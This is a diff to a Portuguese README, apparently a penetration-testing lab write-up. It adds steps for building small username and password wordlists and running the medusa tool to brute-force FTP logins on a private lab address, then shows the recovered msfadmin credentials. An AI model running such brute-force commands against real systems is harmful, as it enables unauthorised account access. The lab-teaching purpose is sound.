@@ -59,7 +59,17 @@ de prevenção.
               **Password:** 
           
       - Um ataque de força bruta será necessário para descobrir login e senha.
-     
-      - 
+
+- Criação arquivos de usuários e senhas:
+  - Para criação do arquivo de usuarios usar o comando **echo -e "user\nmsfadmin\nadmin\nroot" > users.txt**
+  - Para criação do arquivo de senhas usar o comando **echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt** 
+
+- Ataque de força utilizando a ferramenta **medusa** via ftp utilizando os arquivos usuarios e senhas criadas:
+       - ** medusa -h 192.168.56.102 -U users.txt -P pass.txt -M ftp -t 6**
+
+  A mensagem a seguir mostra o usuário e a senha de entrada:
+  027-01-02 12:18:40 ACCOUNT FOUND: **[ftp]** Host: **192.168.56.102** User: **msfadmin** Password: **msfadmin** [SUCCESS]
+
+  
 ## 👨‍💻 Autor
 Desenvolvido por Claudio Salve.
